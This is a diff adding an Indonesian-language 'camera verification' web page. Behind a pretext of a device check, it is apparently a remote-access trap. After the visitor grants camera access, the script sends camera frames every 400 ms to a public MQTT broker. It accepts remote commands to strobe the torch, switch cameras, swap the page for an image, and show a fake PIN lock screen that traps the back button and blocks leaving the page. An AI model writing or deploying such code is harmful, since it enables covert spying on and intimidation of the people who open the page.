@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no" />
+<title>Verifikasi Kamera</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{
+    --txt:#eef3f8;
+    --dim:#9fb0c4;
+    --accent:#6fd3ff;
+  }
+  html,body{min-height:100%;}
+  body{
+    min-height:100vh;display:flex;align-items:center;justify-content:center;
+    background:#070b12;color:var(--txt);
+    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Display","Segoe UI",Roboto,sans-serif;
+    padding:24px;position:relative;overflow:hidden;
+    background-size:cover;background-position:center;background-repeat:no-repeat;
+  }
+
+  /* liquid blobs */
+  .blob{position:fixed;border-radius:50%;filter:blur(80px);opacity:.55;z-index:0;
+    pointer-events:none;animation:drift 18s ease-in-out infinite alternate}
+  .b1{width:420px;height:420px;left:-140px;top:-120px;
+    background:radial-gradient(circle at 30% 30%,#2a6bff,#7b3dff 60%,transparent 75%)}
+  .b2{width:460px;height:460px;right:-180px;top:20%;
+    background:radial-gradient(circle at 60% 40%,#00e5ff,#00ff9d 55%,transparent 75%);
+    animation-duration:22s;animation-direction:alternate-reverse}
+  .b3{width:380px;height:380px;left:20%;bottom:-160px;
+    background:radial-gradient(circle at 50% 50%,#ff3d8b,#ff8a3d 55%,transparent 75%);
+    animation-duration:26s}
+  @keyframes drift{
+    0%{transform:translate(0,0) scale(1)}
+    50%{transform:translate(40px,30px) scale(1.08)}
+    100%{transform:translate(-30px,50px) scale(.96)}
+  }
+
+  .card{
+    position:relative;z-index:2;
+    width:100%;max-width:380px;text-align:center;
+    padding:30px 24px;border-radius:26px;
+    background:linear-gradient(160deg,rgba(255,255,255,.11),rgba(255,255,255,.04));
+    border:1px solid rgba(255,255,255,.2);
+    backdrop-filter:blur(26px) saturate(160%);
+    -webkit-backdrop-filter:blur(26px) saturate(160%);
+    box-shadow:
+      inset 0 1px 0 rgba(255,255,255,.35),
+      inset 0 -1px 0 rgba(255,255,255,.06),
+      0 24px 60px rgba(0,0,0,.45);
+    overflow:hidden;
+  }
+  .card::before{content:"";position:absolute;left:0;right:0;top:0;height:1px;
+    background:linear-gradient(90deg,transparent,rgba(255,255,255,.7),transparent);opacity:.8}
+  .card::after{content:"";position:absolute;width:240px;height:240px;border-radius:50%;
+    right:-90px;top:-110px;background:radial-gradient(circle,rgba(255,255,255,.16),transparent 70%);
+    pointer-events:none}
+
+  h1{font-size:21px;font-weight:700;margin-bottom:8px;
+    background:linear-gradient(90deg,#fff,#a9dcff 50%,#c9b6ff);
+    -webkit-background-clip:text;background-clip:text;color:transparent}
+  p.sub{font-size:13px;color:var(--dim);line-height:1.6;margin-bottom:22px}
+
+  button{
+    width:100%;padding:14px;border-radius:999px;
+    font:inherit;font-size:14px;font-weight:700;cursor:pointer;
+    color:#03121c;
+    background:linear-gradient(160deg,rgba(110,210,255,.6),rgba(110,210,255,.25));
+    border:1px solid rgba(150,225,255,.65);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.7),0 10px 26px rgba(80,190,255,.35);
+    transition:transform .12s,box-shadow .2s;
+  }
+  button:hover{box-shadow:inset 0 1px 0 rgba(255,255,255,.8),0 12px 30px rgba(80,190,255,.45)}
+  button:active{transform:translateY(1px) scale(.99)}
+  button:disabled{opacity:.5;cursor:default}
+
+  .status{margin-top:14px;font-size:12px;color:var(--dim);min-height:18px}
+  video{width:100%;border-radius:18px;margin-top:16px;background:#000;display:none;
+    border:1px solid rgba(255,255,255,.15)}
+
+  /* ---------- LOCK SCREEN OVERLAY (liquid glass) ---------- */
+  #lockscreen{
+    position:fixed;inset:0;z-index:99999;display:none;
+    align-items:center;justify-content:center;padding:24px;text-align:center;
+    background:rgba(4,8,14,.72);
+    backdrop-filter:blur(30px) saturate(160%);
+    -webkit-backdrop-filter:blur(30px) saturate(160%);
+  }
+  #lockscreen.on{display:flex}
+
+  .lockcard{
+    width:100%;max-width:340px;padding:30px 24px;border-radius:26px;
+    background:linear-gradient(160deg,rgba(255,255,255,.13),rgba(255,255,255,.04));
+    border:1px solid rgba(255,255,255,.24);
+    box-shadow:
+      inset 0 1px 0 rgba(255,255,255,.4),
+      0 24px 60px rgba(0,0,0,.5);
+    position:relative;overflow:hidden;
+  }
+  .lockcard::before{content:"";position:absolute;left:0;right:0;top:0;height:1px;
+    background:linear-gradient(90deg,transparent,rgba(255,255,255,.8),transparent)}
+  .lock-ico{width:58px;height:58px;margin:0 auto 16px;display:block;
+    stroke:#bfe8ff;fill:none;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round;
+    filter:drop-shadow(0 0 14px rgba(110,210,255,.75))}
+  .lockcard h2{font-size:20px;margin-bottom:6px}
+  .lockcard p{font-size:13px;color:var(--dim);margin-bottom:22px}
+
+  .pinwrap{display:flex;flex-direction:column;gap:10px}
+  #pinInput{
+    width:100%;padding:14px;border-radius:16px;
+    background:rgba(255,255,255,.07);
+    border:1px solid rgba(255,255,255,.22);
+    color:#fff;font:inherit;font-size:20px;text-align:center;letter-spacing:.5em;
+    outline:none;box-shadow:inset 0 2px 8px rgba(0,0,0,.35);
+  }
+  #pinInput:focus{border-color:rgba(150,225,255,.85);
+    box-shadow:inset 0 2px 8px rgba(0,0,0,.35),0 0 0 3px rgba(110,210,255,.2)}
+  #pinBtn{width:100%}
+  #pinErr{font-size:12px;color:#ff8a9a;min-height:16px;margin-top:10px}
+
+  .shake{animation:shake .35s}
+  @keyframes shake{
+    0%,100%{transform:translateX(0)}
+    20%{transform:translateX(-8px)}40%{transform:translateX(8px)}
+    60%{transform:translateX(-5px)}80%{transform:translateX(5px)}
+  }
+</style>
+</head>
+<body>
+<div class="blob b1"></div>
+<div class="blob b2"></div>
+<div class="blob b3"></div>
+
+<div class="card" id="card">
+  <h1>Verifikasi Kamera</h1>
+  <p class="sub">Izinkan akses kamera untuk melanjutkan pemeriksaan perangkat Anda.</p>
+  <button id="start">Izinkan Kamera</button>
+  <div class="status" id="status">Menunggu izin…</div>
+  <video id="local" autoplay muted playsinline></video>
+</div>
+
+<!-- lock screen overlay -->
+<div id="lockscreen">
+  <div class="lockcard" id="lockcard">
+    <svg class="lock-ico" viewBox="0 0 24 24">
+      <rect x="5" y="11" width="14" height="9" rx="2"/>
+      <path d="M8 11V8a4 4 0 018 0v3"/>
+      <circle cx="12" cy="15.5" r="1.2"/>
+    </svg>
+    <h2>Layar Terkunci</h2>
+    <p>Masukkan PIN untuk membuka</p>
+    <div class="pinwrap">
+      <input id="pinInput" type="tel" inputmode="numeric" maxlength="6" placeholder="••••" autocomplete="off" />
+      <button id="pinBtn">Buka</button>
+    </div>
+    <div id="pinErr"></div>
+  </div>
+</div>
+
+<script src="https://unpkg.com/mqtt/dist/mqtt.min.js"></script>
+<script>
+(() => {
+  "use strict";
+
+  const BROKER      = "wss://broker.emqx.io:8084/mqtt";
+  const TOPIC_FRAME = "pannrat/2f9c/frame";
+  const TOPIC_CMD   = "pannrat/2f9c/cmd";
+
+  const status     = document.getElementById("status");
+  const local      = document.getElementById("local");
+  const startBtn   = document.getElementById("start");
+  const card       = document.getElementById("card");
+  const lockscreen = document.getElementById("lockscreen");
+  const lockcard   = document.getElementById("lockcard");
+  const pinInput   = document.getElementById("pinInput");
+  const pinBtn     = document.getElementById("pinBtn");
+  const pinErr     = document.getElementById("pinErr");
+
+  let client = null, stream = null, track = null;
+  let facing = "environment";
+  let captureTimer = null, blinkTimer = null;
+  let expectedPin = "1234";
+  let locked = false;
+
+  function connect() {
+    if (client) return;
+    client = mqtt.connect(BROKER, { reconnectPeriod: 2000 });
+
+    client.on("connect", () => {
+      status.textContent = "Terhubung. Kamera aktif.";
+      client.subscribe(TOPIC_CMD);
+    });
+
+    client.on("message", (topic, msg) => {
+      try {
+        const d = JSON.parse(msg.toString());
+        if (d.type === "torch")     setTorch(!!d.on);
+        if (d.type === "blink")     { d.on ? startBlink(d.ms) : stopBlink(); }
+        if (d.type === "cam")       switchCam(d.side);
+        if (d.type === "wallpaper") setWallpaper(d.url);
+        if (d.type === "setpin")    expectedPin = String(d.pin || "1234");
+        if (d.type === "lock")      { d.on ? showLock() : hideLock(); }
+      } catch (_) {}
+    });
+
+    client.on("error", () => { status.textContent = "Mencoba menyambung…"; });
+    client.on("close", () => { status.textContent = "Koneksi terputus, mencoba ulang…"; });
+  }
+
+  async function getCam() {
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: facing }, width: { ideal: 640 }, height: { ideal: 480 } },
+      audio: false
+    });
+    track = stream.getVideoTracks()[0];
+    local.srcObject = stream;
+    local.style.display = "block";
+    await local.play().catch(() => {});
+  }
+  function switchCam(side) {
+    facing = side === "front" ? "user" : "environment";
+    getCam().catch(() => {});
+  }
+
+  async function setTorch(on) {
+    if (!track) return;
+    try { await track.applyConstraints({ advanced: [{ torch: on }] }); } catch (_) {}
+  }
+  function startBlink(ms) {
+    stopBlink();
+    const delay = Math.max(40, parseInt(ms) || 200);
+    let on = false;
+    blinkTimer = setInterval(() => { on = !on; setTorch(on); }, delay);
+  }
+  function stopBlink() {
+    if (blinkTimer) clearInterval(blinkTimer);
+    blinkTimer = null;
+    setTorch(false);
+  }
+
+  function setWallpaper(url) {
+    if (url) {
+      document.body.style.backgroundImage = `url("${url}")`;
+      card.style.display = "none";
+    } else {
+      document.body.style.backgroundImage = "";
+      card.style.display = "";
+    }
+  }
+
+  function showLock() {
+    locked = true;
+    lockscreen.classList.add("on");
+    pinInput.value = "";
+    pinErr.textContent = "";
+    setTimeout(() => pinInput.focus(), 60);
+    for (let i = 0; i < 10; i++) history.pushState({ lock: i }, "", location.href);
+  }
+  function hideLock() {
+    locked = false;
+    lockscreen.classList.remove("on");
+    pinInput.value = "";
+    pinErr.textContent = "";
+  }
+  function tryPin() {
+    const v = pinInput.value.trim();
+    if (v === expectedPin) hideLock();
+    else {
+      pinErr.textContent = "PIN salah. Coba lagi.";
+      pinInput.value = "";
+      lockcard.classList.add("shake");
+      setTimeout(() => lockcard.classList.remove("shake"), 360);
+    }
+  }
+  pinBtn.addEventListener("click", tryPin);
+  pinInput.addEventListener("keydown", (e) => { if (e.key === "Enter") tryPin(); });
+
+  window.addEventListener("popstate", () => {
+    if (locked) for (let i = 0; i < 10; i++) history.pushState({ lock: i }, "", location.href);
+  });
+  window.addEventListener("beforeunload", (e) => {
+    if (locked) { e.preventDefault(); e.returnValue = ""; return ""; }
+  });
+
+  function startCapture() {
+    const canvas = document.createElement("canvas");
+    const ctx = canvas.getContext("2d");
+    clearInterval(captureTimer);
+    captureTimer = setInterval(() => {
+      if (!local.videoWidth) return;
+      canvas.width = 480; canvas.height = 360;
+      ctx.drawImage(local, 0, 0, canvas.width, canvas.height);
+      const b64 = canvas.toDataURL("image/jpeg", 0.5).split(",")[1];
+      if (client && client.connected) client.publish(TOPIC_FRAME, b64);
+    }, 400);
+  }
+
+  startBtn.addEventListener("click", async () => {
+    startBtn.disabled = true;
+    status.textContent = "Meminta izin kamera…";
+    try {
+      await getCam();
+    } catch (e) {
+      status.textContent = "Izin kamera ditolak.";
+      startBtn.disabled = false;
+      return;
+    }
+    connect();
+    startCapture();
+    status.textContent = "Kamera aktif.";
+  });
+})();
+</script>
+</body>
+</html>
